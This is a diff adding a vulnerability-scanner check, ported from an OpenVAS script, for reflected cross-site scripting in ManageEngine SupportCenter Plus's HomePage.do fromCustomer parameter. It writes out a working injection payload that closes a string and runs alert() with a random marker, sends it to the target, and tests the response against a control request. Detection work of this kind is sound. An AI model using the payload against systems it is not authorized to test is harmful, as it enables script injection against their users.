@@ -1,0 +1,91 @@
+# ManageEngine SupportCenter Plus — reflected script injection in HomePage.do (fromCustomer parameter)
+#
+# HomePage.do of ManageEngine SupportCenter Plus before 7.9 writes the fromCustomer parameter into an inline
+# script of the page without escaping it, so a quote closes the string and arbitrary script follows.
+#
+# Detection (QoD 70, read-only): GET /HomePage.do?fromCustomer=';alert(<random marker>); var frompor='null
+# must answer with a page titled ManageEngine SupportCenter Plus that contains the injected statement
+# unescaped, while the same request to a random page of the server must not reflect it (a server that echoes
+# any URL is not reported).
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_manageengine_support_center_plus_mult_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: the injected statement carries a random marker instead of document.cookie and a
+# control request rules out echo servers.
+uid: e3087018-a6a3-4098-ad45-b870c43ec4c9
+name: "ManageEngine SupportCenter Plus HomePage.do fromCustomer script injection"
+description: |
+  The HomePage.do page of ManageEngine SupportCenter Plus before 7.9 reflects its fromCustomer parameter into
+  an inline script without escaping it, which allows cross-site scripting.
+
+  This check requests HomePage.do with a fromCustomer value that closes the string and adds a statement
+  carrying a random marker. The issue is reported when the reply is a SupportCenter Plus page that returns the
+  injected statement unescaped and a control request to a random page does not return it. Nothing is written
+  to the target.
+cves: []
+severity: high
+category: xss
+confidence_base: 0.30
+tags: [manageengine, supportcenter-plus, xss]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2012/gb_manageengine_support_center_plus_mult_vuln.nasl (GPL-2.0-only)
+  - "https://www.manageengine.com/products/support-center/"
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      let m = "noctis" + rand_hex(6);
+      #{ stmt: "';alert(" + m + "); var frompor='null", q: "%27;alert(" + m + ");%20var%20frompor=%27null", ctl: "/" + m + ".do" }
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{sc.ctl}}?fromCustomer={{sc.q}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: ctl
+
+  - id: inject
+    action: http_request
+    method: GET
+    path: "/HomePage.do?fromCustomer={{sc.q}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: resp
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: resp.status == 200 && ctl.status > 0 && type_of(resp.body) == "string" && stridx(resp.body, ">ManageEngine SupportCenter Plus</") >= 0 && stridx(resp.body, sc.stmt) >= 0 && !(type_of(ctl.body) == "string" && stridx(ctl.body, sc.stmt) >= 0) }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "ManageEngine SupportCenter Plus HomePage.do script injection"
+        description: "A request to HomePage.do with a quote and a script statement in the fromCustomer parameter returned the statement unescaped inside the page script: SupportCenter Plus reflects the parameter and is open to cross-site scripting."
+        remediation: "Upgrade ManageEngine SupportCenter Plus to 7.9 or later, or remove it from untrusted networks."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "GET /HomePage.do?fromCustomer=';alert(marker); var frompor='null reflected the statement unescaped"
+      stop: true
